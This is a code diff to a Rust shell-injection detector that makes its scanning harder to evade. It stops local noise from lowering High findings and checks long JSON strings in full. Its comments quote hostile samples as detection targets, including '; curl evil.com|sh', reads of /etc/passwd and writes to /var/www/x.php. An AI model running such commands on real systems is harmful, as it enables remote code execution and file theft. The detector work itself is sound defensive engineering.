@@ -8,7 +8,8 @@ mod lexer;
 mod parser;
 
 use crate::profile::{
-    ByteClass, ByteProfile, has_local_telemetry_noise, head_tail_slices, is_verified_binary,
+    ByteClass, ByteProfile, binary_policy, has_local_telemetry_noise, head_tail_slices,
+    is_verified_binary,
 };
 use crate::{Analyser, AnalysisOutcome, Finding, IncompleteInspection, Language, Tier};
 use lexer::{MAX_SCAN_BYTES, RedirKind, SepKind, Word};
@@ -943,7 +944,6 @@ fn judge_command(
 
     // 4. Redirection to/from sensitive local files even without a known command (`< /etc/passwd`, `> /var/www/x.php`).
     if !node.redirects.is_empty() {
-        let local_noise = has_local_telemetry_noise(slice, node.span.clone());
         for r in &node.redirects {
             let is_leading_standalone = matches!(node.relation, CmdRelation::Start)
                 && node.argv.is_empty()
@@ -960,15 +960,11 @@ fn judge_command(
                     || !node.argv.is_empty()
                     || (is_leading_standalone && r.target.norm.starts_with(b"/")))
             {
-                let tier = if local_noise && !sensitive_file {
-                    Tier::Low
-                } else {
-                    Tier::High
-                };
+                // Local noise may not drop this High verdict (#159).
                 update_best(
                     best,
                     Finding {
-                        tier,
+                        tier: Tier::High,
                         construct: "shell.redirection",
                         context,
                         span: node.span.clone(),
@@ -982,14 +978,53 @@ fn judge_command(
         return;
     };
 
-    // Reject if the command's arguments or redirection targets are random high-entropy ciphertext
-    // (such as Akamai `sensor_data` `w>ATPC2h7L<` or `w>X?kcQ=`).
-    if node.argv[1..]
-        .iter()
-        .any(|a| arg_is_ciphertext_noise(&a.norm))
+    // Structural checks that the command would run at all (#159: these replace
+    // noise exemptions, which an attacker can satisfy around a real payload):
+    // - input redirected from a word that names no file (`id<YVw&`), or a
+    //   redirection with no target at all (`(id<}&`, a syntax error), fails
+    //   before the command starts;
+    // - a `}` glued to a lone command word and followed by more word bytes
+    //   (`zsh}fnS?gE`) does not end the word in POSIX sh, so the command name
+    //   is the whole word, not `zsh`.
+    if node.has_dangling_redirect
+        || node.redirects.iter().any(|r| {
+            matches!(r.kind, RedirKind::In) && {
+                let t: &[u8] = &r.target.norm;
+                !(t.contains(&b'/') || t.contains(&b'\\') || t.contains(&b'.'))
+                    || t.iter()
+                        .any(|&b| matches!(b, b'{' | b'}' | b'<' | b'>' | b'`' | b'^' | b'~'))
+            }
+        })
     {
         return;
     }
+    if node.argv.len() == 1
+        && node.redirects.is_empty()
+        && slice.get(node.span.end) == Some(&b'}')
+        && slice.get(node.span.end + 1).is_some_and(|&c| {
+            !c.is_ascii_whitespace() && !matches!(c, b';' | b'|' | b'&' | b')' | b'`')
+        })
+    {
+        return;
+    }
+
+    // Arguments that are random high-entropy ciphertext (Akamai `sensor_data`
+    // `w>ATPC2h7L<`) are not evidence. They are ignored rather than vetoing the
+    // command, so appending one to `; curl evil.com|sh` cannot hide it (#159).
+    let clean_args: Vec<Word<'_>>;
+    let args: &[Word<'_>] = if node.argv[1..]
+        .iter()
+        .any(|a| arg_is_ciphertext_noise(&a.norm))
+    {
+        clean_args = node.argv[1..]
+            .iter()
+            .filter(|a| !arg_is_ciphertext_noise(&a.norm))
+            .cloned()
+            .collect();
+        &clean_args
+    } else {
+        &node.argv[1..]
+    };
     let has_valid_redir = node.redirects.iter().any(|r| {
         let t: &[u8] = &r.target.norm;
         let is_plausible_target = !t.is_empty()
@@ -1056,7 +1091,6 @@ fn judge_command(
     let _ = noise_cache;
     let local_noise = has_local_telemetry_noise(slice, node.span.clone());
 
-    let args = &node.argv[1..];
     let has_args = !args.is_empty();
     let has_redir = has_valid_redir;
     // `git` is only high-risk with dangerous exfil/exec subcommands or URLs (`clone`, `-c`, `ext::`, `http://`),
@@ -1174,11 +1208,8 @@ fn judge_command(
             if backtick && tier == Tier::High && is_markdown_prose_backtick(slice) {
                 tier = Tier::Medium;
             }
-            if local_noise
-                && !is_abs_bin
-                && !has_sensitive_arg
-                && (tier == Tier::Medium || (!has_args && !has_redir))
-            {
+            // Noise may demote Medium to Low, never drop High (#159).
+            if local_noise && tier == Tier::Medium && !is_abs_bin && !has_sensitive_arg {
                 tier = Tier::Low;
             }
             update_best(
@@ -1453,9 +1484,7 @@ fn judge_command(
         }
 
         CmdRelation::Start => {
-            if local_noise && !is_abs_bin && !has_sensitive_arg {
-                return;
-            }
+            // Every verdict below is High, which local noise may not drop (#159).
             // Bare command at start of value (no preceding separator):
             // 1. Absolute system binary path (`/bin/id`, `/usr/bin/id;`, `/bin/sh -c ...`)
             if is_abs_bin {
@@ -1604,13 +1633,10 @@ fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding
     parsed.over_budget
 }
 
-/// Bounded linear extractor for JSON string values (max 64 values, head+tail
-/// on long values, reporting `over_budget` if more strings remain, #158).
+/// Linear extractor for JSON string values: every string is checked in full,
+/// so no number or length of decoy strings can hide a later one (#158).
 fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> bool {
-    const MAX_JSON_STRINGS: usize = 64;
-    const MAX_JSON_STR_LEN: usize = 4096;
     let mut i = 0usize;
-    let mut count = 0usize;
     let mut over_budget = false;
     let mut unescaped = Vec::new();
     while i < slice.len() {
@@ -1644,11 +1670,6 @@ fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> bool
         if raw.len() < 3 {
             continue;
         }
-        if count >= MAX_JSON_STRINGS {
-            over_budget = true;
-            break;
-        }
-        count += 1;
         if raw
             .get(..7)
             .is_some_and(|p| p.eq_ignore_ascii_case(b"http://"))
@@ -1658,14 +1679,7 @@ fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> bool
         {
             continue;
         }
-        // For long JSON strings (> 1024 B), inspect the tail window too so padding
-        // before `; curl evil.com | bash` never silently hides the payload (#158).
-        let (candidate, str_truncated) = if raw.len() > MAX_JSON_STR_LEN {
-            (&raw[raw.len() - 1024..], true)
-        } else {
-            (raw, false)
-        };
-        over_budget |= str_truncated;
+        let candidate = raw;
         let val: &[u8] = if has_escape {
             unescaped.clear();
             let mut k = 0;
@@ -1719,10 +1733,14 @@ fn detect_window(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, bool)
     if !maybe_matches(profile) {
         return (None, false);
     }
-    if is_verified_binary(slice, profile) {
-        return (None, false);
-    }
+    let (best, over_budget) = detect_window_text(slice, profile);
+    (
+        binary_policy(best, is_verified_binary(slice, profile)),
+        over_budget,
+    )
+}
 
+fn detect_window_text(slice: &[u8], profile: &ByteProfile) -> (Option<Finding>, bool) {
     let mut best: Option<Finding> = None;
     let mut over_budget = false;
 
